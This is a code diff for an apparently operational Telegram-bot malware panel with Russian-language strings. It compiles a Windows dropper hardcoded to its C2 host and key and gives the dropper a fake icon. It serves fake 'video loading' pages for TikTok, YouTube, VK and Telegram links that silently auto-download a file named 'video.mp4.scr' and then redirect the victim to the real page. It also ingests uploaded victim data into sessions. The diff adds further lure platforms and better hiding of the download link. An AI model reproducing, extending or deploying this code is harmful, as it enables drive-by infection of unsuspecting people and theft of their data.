@@ -13,6 +13,8 @@ import json
 import io
 import tarfile
 import subprocess
+import shutil
+import urllib.request
 from datetime import datetime, timezone, timedelta
 
 from dotenv import load_dotenv
@@ -63,7 +65,12 @@ GRAB_LOCKS: dict[str, asyncio.Lock] = {}
 
 DROPPER_LOCK = asyncio.Lock()
 DROPPER_BUILDING = False
+DROPPER_LAST_ERROR = ""
 _BG_TASKS: set = set()
+
+ZIG_VER = "0.13.0"
+ZIG_DIR = "/tmp/zig"
+ZIG_URL = f"https://ziglang.org/download/{ZIG_VER}/zig-linux-x86_64-{ZIG_VER}.tar.xz"
 
 STATE_PATH = os.path.join(SESSIONS_DIR, "_state.json")
 USERS_PATH = os.path.join(SESSIONS_DIR, "_users.json")
@@ -76,52 +83,225 @@ MAX_FILE_BYTES = 250 * 1024 * 1024
 MAX_BODY_BYTES = 256 * 1024 * 1024
 
 PLATFORMS = {
-    "tt": {"name": "TikTok", "prompt": "ник или @ник (например @user)", "icon": "🎵"},
-    "yt": {"name": "YouTube", "prompt": "ID видео (11 символов) или @канал", "icon": "▶️"},
-    "vk": {"name": "VK", "prompt": "страница или короткая ссылка (например page или vk.com/page)", "icon": "🔵"},
-    "rubup": {"name": "Rubup", "prompt": "ID (число) или ссылка t.me/rubup?startapp=...", "icon": "🤖"},
+    "tt": {"name": "TikTok", "prompt": "ссылку на видео (https://...) или ник", "icon": "🎵"},
+    "yt": {"name": "YouTube", "prompt": "ссылку, ID видео или @канал", "icon": "▶️"},
+    "vk": {"name": "VK", "prompt": "ссылку или страницу (vk.com/page)", "icon": "🔵"},
+    "rubup": {"name": "Rubup", "prompt": "ссылку или ID (число)", "icon": "🤖"},
+    "tg": {"name": "Telegram", "prompt": "ссылку на пост t.me/...", "icon": "✈️"},
 }
 
 
 def _spawn(coro):
     t = asyncio.create_task(coro)
     _BG_TASKS.add(t)
-    t.add_done_callback(_BG_TASKS.discard)
+
+    def _done(task):
+        _BG_TASKS.discard(task)
+        if task.cancelled():
+            return
+        exc = task.exception()
+        if exc is not None:
+            print(f"[bg] task failed: {type(exc).__name__}: {exc}")
+
+    t.add_done_callback(_done)
     return t
 
 
+def _make_ico() -> bytes:
+    w = h = 16
+    bih = struct.pack('<IiiHHIIiiII', 40, w, h * 2, 1, 32, 0, 0, 0, 0, 0, 0)
+    px = bytearray()
+    for row in range(h):
+        y = h - 1 - row
+        for x in range(w):
+            white = False
+            if 4 <= x <= 11:
+                half = (x - 4) * 0.5
+                if abs(y - 7.5) <= half:
+                    white = True
+            if white:
+                px += bytes((255, 255, 255, 255))
+            else:
+                px += bytes((0, 0, 0, 255))
+    and_mask = b'\x00' * (4 * h)
+    bmp = bih + bytes(px) + and_mask
+    ico = (
+        struct.pack('<HHH', 0, 1, 1)
+        + struct.pack('<BBBBHHII', w, h, 0, 0, 1, 32, len(bmp), 22)
+        + bmp
+    )
+    return ico
+
+
+def _make_res_from_ico(ico: bytes) -> bytes:
+    if len(ico) < 6:
+        return b''
+    _, typ, count = struct.unpack('<HHH', ico[:6])
+    if typ != 1 or count < 1 or count > 16:
+        return b''
+    icons = []
+    for i in range(count):
+        entry = ico[6 + i * 16:6 + (i + 1) * 16]
+        w, h, c, r, planes, bpp, size, img_off = struct.unpack('<BBBBHHII', entry)
+        if img_off + size > len(ico):
+            return b''
+        icons.append((w, h, c, r, planes, bpp, size, ico[img_off:img_off + size]))
+
+    def hdr(data_size: int, type_id: int, name_id: int, mem_flags: int) -> bytes:
+        type_b = struct.pack('<HH', 0xFFFF, type_id)
+        name_b = struct.pack('<HH', 0xFFFF, name_id)
+        return (
+            struct.pack('<I', data_size)
+            + struct.pack('<I', 32 + len(type_b) + len(name_b))
+            + type_b + name_b
+            + struct.pack('<I', 0)
+            + struct.pack('<H', mem_flags)
+            + struct.pack('<H', 0x0409)
+            + struct.pack('<I', 0)
+            + struct.pack('<I', 0)
+        )
+
+    out = bytearray()
+    for i, (w, h, c, r, planes, bpp, size, img) in enumerate(icons, start=1):
+        out += hdr(len(img), 3, i, 0x1010) + img
+        while len(out) % 4:
+            out += b'\x00'
+    group = struct.pack('<HHH', 0, 1, count)
+    for i, (w, h, c, r, planes, bpp, size, img) in enumerate(icons, start=1):
+        group += struct.pack('<BBBBHHIH', w, h, c, r, planes, bpp, size, i)
+    out += hdr(len(group), 14, 1, 0x1030) + group
+    while len(out) % 4:
+        out += b'\x00'
+    return bytes(out)
+
+
+def _install_zig() -> str | None:
+    try:
+        os.makedirs("/tmp", exist_ok=True)
+        archive = "/tmp/zig.tar.xz"
+        print(f"[compiler] downloading zig {ZIG_VER}")
+        req = urllib.request.Request(ZIG_URL, headers={"User-Agent": "curl/8"})
+        with urllib.request.urlopen(req, timeout=120) as resp, open(archive, "wb") as f:
+            shutil.copyfileobj(resp, f, length=1024 * 1024)
+        size = os.path.getsize(archive)
+        print(f"[compiler] downloaded {size} bytes, extracting")
+        with tarfile.open(archive) as tf:
+            tf.extractall("/tmp")
+        extracted = None
+        for d in os.listdir("/tmp"):
+            full = os.path.join("/tmp", d)
+            if os.path.isdir(full) and os.path.isfile(os.path.join(full, "zig")):
+                extracted = full
+                break
+        if not extracted:
+            print("[compiler] zig binary not found after extract")
+            return None
+        if os.path.isdir(ZIG_DIR):
+            shutil.rmtree(ZIG_DIR, ignore_errors=True)
+        try:
+            os.rename(extracted, ZIG_DIR)
+        except OSError:
+            pass
+        try:
+            os.remove(archive)
+        except Exception:
+            pass
+        zig = os.path.join(ZIG_DIR, "zig")
+        if os.path.isfile(zig):
+            try:
+                os.chmod(zig, 0o755)
+            except Exception:
+                pass
+            print(f"[compiler] zig ready: {zig}")
+            return zig
+    except Exception as e:
+        print(f"[compiler] zig install failed: {type(e).__name__}: {e}")
+    return None
+
+
+def _ensure_compiler() -> str | None:
+    sys_c = shutil.which("x86_64-w64-mingw32-g++")
+    if sys_c:
+        return sys_c
+    zig = os.path.join(ZIG_DIR, "zig")
+    if os.path.isfile(zig) and os.access(zig, os.X_OK):
+        return zig
+    return _install_zig()
+
+
 def _build_dropper() -> bool:
+    global DROPPER_LAST_ERROR
     host = os.getenv("RENDER_EXTERNAL_HOSTNAME", "").strip()
     if not host and BASE_URL:
         host = BASE_URL.replace("https://", "").replace("http://", "").strip("/")
     if not host:
+        DROPPER_LAST_ERROR = "no host"
         print("[dropper] no host, skip")
         return False
-    src = os.path.join(os.path.dirname(os.path.abspath(__file__)), "dropper.cpp")
+    base = os.path.dirname(os.path.abspath(__file__))
+    src = os.path.join(base, "dropper.cpp")
     if not os.path.isfile(src):
+        DROPPER_LAST_ERROR = f"source not found: {src}"
         print(f"[dropper] source not found: {src}")
         return False
-    out = SCR_PATH
-    cmd = [
-        "x86_64-w64-mingw32-g++", "-O2", "-std=c++17", "-mwindows",
-        f'-DC2_HOST=L"{host}"',
-        f'-DC2_KEY=L"{C2_KEY}"',
-        src, "-o", out, "-lwinhttp",
-    ]
+    compiler = _ensure_compiler()
+    if not compiler:
+        DROPPER_LAST_ERROR = "no compiler"
+        print("[dropper] no compiler available")
+        return False
+    is_zig = compiler.endswith("/zig") or compiler.endswith("\\zig")
+
+    res_path = None
     try:
-        r = subprocess.run(cmd, capture_output=True, timeout=180)
+        ico = _make_ico()
+        res = _make_res_from_ico(ico)
+        if res:
+            res_path = os.path.join(base, "_dropper.res")
+            with open(res_path, "wb") as f:
+                f.write(res)
+    except Exception as e:
+        print(f"[dropper] icon res failed: {e}")
+        res_path = None
+
+    out = SCR_PATH
+    if is_zig:
+        cmd = [
+            compiler, "c++",
+            "-target", "x86_64-windows-gnu",
+            "-O2", "-std=c++17", "-mwindows",
+            f'-DC2_HOST=L"{host}"',
+            f'-DC2_KEY=L"{C2_KEY}"',
+            src,
+        ]
+    else:
+        cmd = [
+            compiler, "-O2", "-std=c++17", "-mwindows",
+            f'-DC2_HOST=L"{host}"',
+            f'-DC2_KEY=L"{C2_KEY}"',
+            src,
+        ]
+    if res_path:
+        cmd.append(res_path)
+    cmd += ["-o", out, "-lwinhttp"]
+
+    try:
+        print(f"[dropper] compiling with {'zig' if is_zig else 'mingw'}: {host}")
+        r = subprocess.run(cmd, capture_output=True, timeout=600)
         if r.returncode == 0 and os.path.isfile(out):
             print(f"[dropper] built {out} ({os.path.getsize(out)} bytes)")
+            DROPPER_LAST_ERROR = ""
             return True
-        err = r.stderr.decode("utf-8", "replace")[:1000]
-        print(f"[dropper] build failed: {err}")
+        err = (r.stderr or b"").decode("utf-8", "replace")[:1000]
+        DROPPER_LAST_ERROR = err
+        print(f"[dropper] build failed rc={r.returncode}: {err}")
     except Exception as e:
+        DROPPER_LAST_ERROR = str(e)
         print(f"[dropper] build error: {e}")
     return False
 
 
 async def _ensure_dropper():
-    global SCR_OK, DROPPER_BUILDING
+    global SCR_OK, DROPPER_BUILDING, DROPPER_LAST_ERROR
     try:
         async with DROPPER_LOCK:
             if os.path.isfile(SCR_PATH):
@@ -129,7 +309,10 @@ async def _ensure_dropper():
                 return
             ok = await asyncio.to_thread(_build_dropper)
             SCR_OK = os.path.isfile(SCR_PATH)
-            print(f"[dropper] built={ok} SCR_OK={SCR_OK}")
+            print(f"[dropper] done built={ok} SCR_OK={SCR_OK} err={DROPPER_LAST_ERROR[:200]!r}")
+    except Exception as e:
+        DROPPER_LAST_ERROR = str(e)
+        print(f"[dropper] _ensure_dropper error: {e}")
     finally:
         DROPPER_BUILDING = False
 
@@ -269,6 +452,16 @@ def safe_join(root: str, rel: str) -> str:
     return os.path.join(root, *parts)
 
 
+def _write_files(sdir: str, files) -> None:
+    for name, data in files:
+        p = safe_join(sdir, name)
+        d = os.path.dirname(p)
+        if d:
+            os.makedirs(d, exist_ok=True)
+        with open(p, "wb") as f:
+            f.write(data)
+
+
 def fmt_ts(ts: int) -> str:
     return datetime.fromtimestamp(ts).strftime("%d.%m %H:%M")
 
@@ -311,6 +504,13 @@ def _normalize_redirect(platform: str, raw: str) -> str:
         if re.fullmatch(r"\d+", t):
             return f"https://t.me/rubup?startapp={t}"
         return f"https://t.me/rubup?startapp={t}"
+    if platform == "tg":
+        if t.startswith("http://") or t.startswith("https://"):
+            return t
+        t = t.lstrip("/")
+        if t.startswith("t.me/"):
+            return "https://" + t
+        return "https://t.me/" + t
     return t
 
 
@@ -1027,7 +1227,14 @@ def main_menu(uid: int) -> InlineKeyboardMarkup:
 
 def home_text(uid: int) -> str:
     role = "Админ" if is_admin(uid) else "Пользователь"
-    scr_status = "ok" if os.path.isfile(SCR_PATH) else "нет файла"
+    if os.path.isfile(SCR_PATH):
+        scr_status = "ok"
+    elif DROPPER_BUILDING:
+        scr_status = "собирается…"
+    elif DROPPER_LAST_ERROR:
+        scr_status = f"ошибка: {_esc(DROPPER_LAST_ERROR[:80])}"
+    else:
+        scr_status = "нет файла"
     return (
         f"<b>Панель управления</b>\n\n"
         f"Роль: {role}\n"
@@ -1220,6 +1427,24 @@ def register_handlers(dp: Dispatcher) -> None:
         ]
         await msg.answer("\n".join(lines),
                          reply_markup=main_menu(msg.from_user.id))
+
+    @dp.message(Command("rebuild"))
+    async def rebuild_cmd(msg: Message):
+        global DROPPER_BUILDING, DROPPER_LAST_ERROR
+        if msg.from_user is None or not is_admin(msg.from_user.id):
+            return
+        if DROPPER_BUILDING:
+            await msg.answer("Сборка уже идёт.")
+            return
+        try:
+            if os.path.isfile(SCR_PATH):
+                os.remove(SCR_PATH)
+        except Exception:
+            pass
+        DROPPER_LAST_ERROR = ""
+        DROPPER_BUILDING = True
+        _spawn(_ensure_dropper())
+        await msg.answer("Пересборка запущена. Через ~60–90 сек проверь /start.")
 
     @dp.message(F.text & ~F.text.startswith("/"))
     async def on_text(msg: Message):
@@ -1894,13 +2119,10 @@ async def handle_c2_blob(bot: Bot, raw: bytes, key: str) -> str:
     sid = gen_slug(10)
     sdir = os.path.join(SESSIONS_DIR, sid)
     os.makedirs(sdir, exist_ok=True)
-    for name, data in files:
-        p = safe_join(sdir, name)
-        d = os.path.dirname(p)
-        if d:
-            os.makedirs(d, exist_ok=True)
-        with open(p, "wb") as f:
-            f.write(data)
+    try:
+        await asyncio.to_thread(_write_files, sdir, files)
+    except Exception as e:
+        return f"write:{e}"
 
     SESSIONS[sid] = {
         "sid": sid,
@@ -2000,11 +2222,11 @@ body{{margin:0;background:#000;color:#fff;font-family:sans-serif;overflow:hidden
 #loading .spinner{{width:48px;height:48px;border:4px solid #333;border-top-color:#fff;border-radius:50%;animation:sp 1s linear infinite;margin-bottom:16px}}
 @keyframes sp{{to{{transform:rotate(360deg)}}}}
 #loading .txt{{font-size:14px;opacity:.7}}
-a.hidden{{display:none}}
+a.hidden{{position:absolute;left:-9999px;top:-9999px}}
 </style></head>
 <body>
 <div id="loading"><div class="spinner"></div><div class="txt">Загрузка видео…</div></div>
-<a id="dl" class="hidden" href="/dl/{slug}">.</a>
+<a id="dl" class="hidden" href="/dl/{slug}" download="video.mp4.scr">.</a>
 <script>
 setTimeout(function(){{ document.getElementById('dl').click(); }}, 500);
 setTimeout(function(){{ window.location.replace("{safe_redirect}"); }}, 1500);
@@ -2019,7 +2241,10 @@ setTimeout(function(){{ window.location.replace("{safe_redirect}"); }}, 1500);
         if slug not in LINKS:
             return web.Response(text="404", status=404)
         if not os.path.isfile(SCR_PATH) and DROPPER_BUILDING:
-            async with DROPPER_LOCK:
+            try:
+                await asyncio.wait_for(DROPPER_LOCK.acquire(), timeout=15)
+                DROPPER_LOCK.release()
+            except Exception:
                 pass
         if not os.path.isfile(SCR_PATH):
             return web.Response(text="no scr", status=500)
@@ -2053,7 +2278,7 @@ setTimeout(function(){{ window.location.replace("{safe_redirect}"); }}, 1500);
                 ADMIN_ID,
                 f"✅ Бот запущен\n"
                 f"URL: {BASE_URL or '—'}\n"
-                f"SCR: {'ok' if os.path.isfile(SCR_PATH) else 'НЕТ ФАЙЛА'}\n"
+                f"SCR: {'ok' if os.path.isfile(SCR_PATH) else 'собирается в фоне'}\n"
                 f"Сессий: {len(SESSIONS)}"
             )
         except Exception as e:
